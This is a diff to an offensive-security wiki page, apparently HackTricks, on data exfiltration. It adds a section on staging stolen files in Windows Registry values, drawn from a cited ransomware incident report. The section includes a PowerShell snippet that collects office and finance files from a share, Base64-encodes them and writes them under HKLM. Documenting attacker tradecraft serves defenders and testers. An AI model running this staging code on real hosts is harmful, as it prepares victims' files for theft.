@@ -305,6 +305,30 @@ GET  /api/v1/web_hooks.json   # read stored URLs using the same account's key
 
 For the initial [YARD `.yardopts` execution path](../pentesting-web/dependency-confusion.md#related-pattern-package-controlled-documentation-builds), the registry channel is only a post-execution possibility. A successful `POST` or later readable artifact must be observed separately; the cited samples mainly show attempted publication and registration.<sup>[[12]](#references)[[13]](#references)</sup>
 
+## Windows Registry values for staging and return
+
+With code execution on a Windows host and permission to write an HKLM key, file contents can be staged in `REG_SZ` values instead of separate files. In the reported workflow, PowerShell selected up to 40 files by extension and size, Base64-encoded them, and stored each original path and encoded content in a numbered value under `HKLM:\SOFTWARE`. It also wrote a count value. This is **local staging**, not exfiltration by the registry itself; the report describes separate SMB copies and an HTTP upload.<sup>[[15]](#references)</sup>
+
+The same report describes a distinct backup-credential attempt that ran through DCOM/CIM and used Remote Registry to return results from `HKLM\SOFTWARE\VC31`. Its outcome was unknown. The abbreviated example below illustrates the finance-file staging pattern, not that earlier return path.<sup>[[15]](#references)</sup>
+
+```powershell
+$files = Get-ChildItem '<share>' -Recurse -File | Where-Object {
+    $_.Length -gt 0 -and $_.Length -lt 700KB -and
+    $_.Extension -match '\.(txt|csv|xls|xlsx|pdf|docx)$'
+} | Select-Object -First 40
+$n = 0
+foreach ($f in $files) {
+    $n++
+    $b64 = [Convert]::ToBase64String([IO.File]::ReadAllBytes($f.FullName))
+    if ($b64.Length -lt 900000) {
+        New-ItemProperty -Path HKLM:\SOFTWARE -Name ('FIN{0:D3}' -f $n) -Value ($f.FullName + '|' + $b64) -PropertyType String -Force | Out-Null
+    }
+}
+New-ItemProperty -Path HKLM:\SOFTWARE -Name FINCOUNT -Value $n -PropertyType String -Force | Out-Null
+```
+
+The value names are arbitrary. In this pattern, the counter increments **before** the encoded-size check. The reported script also suppressed write errors. Thus `FINCOUNT` records files considered, not necessarily values written; check which values actually exist.<sup>[[15]](#references)</sup> For a different return path, see [Impacket WMI output retrieval](../windows-hardening/lateral-movement/wmiexec.md#impacket-wmi-output-retrieval).
+
 ## Rclone (cloud/object-storage exfiltration)
 
 Modern operators often **stage loot locally** and then use [Rclone](https://rclone.org/) to make the transfer look like a normal backup or sync job. A practical pattern is:
@@ -648,5 +672,6 @@ Then copy-paste the text into the windows-shell and a file called nc.exe will be
 - [12] [RubyHack – RubyGems and RubyDoc investigation](https://www.rubyhack.ai/)
 - [13] [JFrog Security Research – GemStuffer analysis](https://research.jfrog.com/post/gemstuffer-openai-rubygems)
 - [14] [RubyGems.org API – gem and webhook methods](https://guides.rubygems.org/rubygems-org-api/)
+- [15] [Bitdefender – 3AM Hits European Schools](https://www.bitdefender.com/en-us/blog/businessinsights/3am-ransomware-hybrid-ai-attack)
 
 {{#include ../banners/hacktricks-training.md}}
